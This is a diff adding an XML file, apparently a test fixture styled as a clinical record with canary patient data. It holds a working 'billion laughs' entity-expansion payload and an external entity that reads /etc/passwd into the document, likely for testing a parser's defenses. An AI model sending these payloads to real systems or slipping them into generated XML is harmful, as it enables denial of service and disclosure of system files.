@@ -1,0 +1,13 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<ClinicalDocument>
+  <patient><name>CANARY-XXE-01 Arvind Mishra</name><aadhaar>778899001122</aadhaar></patient>
+  <payload>&lol4;</payload>
+  <leak>&xxe;</leak>
+</ClinicalDocument>
